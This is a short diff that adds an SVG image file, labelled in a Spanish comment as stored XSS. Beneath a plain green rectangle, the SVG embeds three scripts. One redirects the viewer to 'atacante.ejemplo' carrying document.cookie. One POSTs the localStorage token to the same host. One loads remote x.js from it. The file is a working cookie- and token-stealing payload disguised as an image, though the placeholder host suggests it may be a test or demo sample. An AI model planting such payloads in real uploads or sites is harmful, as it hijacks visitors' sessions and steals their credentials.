@@ -1,0 +1,9 @@
+<!-- XSS almacenado: un script que manda las cookies y el token a otro sitio -->
+<svg xmlns="http://www.w3.org/2000/svg" width="40" height="20" viewBox="0 0 40 20">
+<rect id="dibujo" width="40" height="20" fill="#2f5d46"/>
+<script>document.location = 'https://atacante.ejemplo/robar?c=' + encodeURIComponent(document.cookie)</script>
+<script type="text/ecmascript"><![CDATA[
+    fetch('https://atacante.ejemplo/token', { method: 'POST', body: localStorage.getItem('token') })
+]]></script>
+<script type="application/javascript" href="https://atacante.ejemplo/x.js"/>
+</svg>
